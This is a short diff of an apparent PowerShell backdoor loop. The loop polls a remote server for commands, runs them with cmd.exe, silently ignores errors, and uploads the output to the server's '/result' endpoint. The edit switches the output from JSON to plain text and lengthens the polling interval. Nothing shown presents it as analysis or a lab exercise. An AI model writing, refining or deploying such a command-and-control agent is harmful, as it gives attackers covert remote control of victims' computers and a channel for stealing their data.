@@ -10,13 +10,11 @@ while ($true) {
       $cmd = $cmd.Replace('\"', '"').Replace('\\', '\')
       if ($cmd.Length -gt 0) {
         $out = & cmd.exe /c $cmd 2>&1 | Out-String
-        $out = $out.Replace('\', '\\').Replace('"', '\"').Replace("`r", '').Replace("`n", '\n')
-        $body = '{"output":"' + $out + '"}'
-        $wc.Headers.Add("Content-Type", "application/json")
-        $null = $wc.UploadString("$base/result", "POST", $body)
+        $wc.Headers.Add("Content-Type", "text/plain; charset=utf-8")
+        $null = $wc.UploadString("$base/result", "POST", $out)
       }
     }
   } catch {
   }
-  Start-Sleep -Seconds 4
+  Start-Sleep -Seconds 5
 }
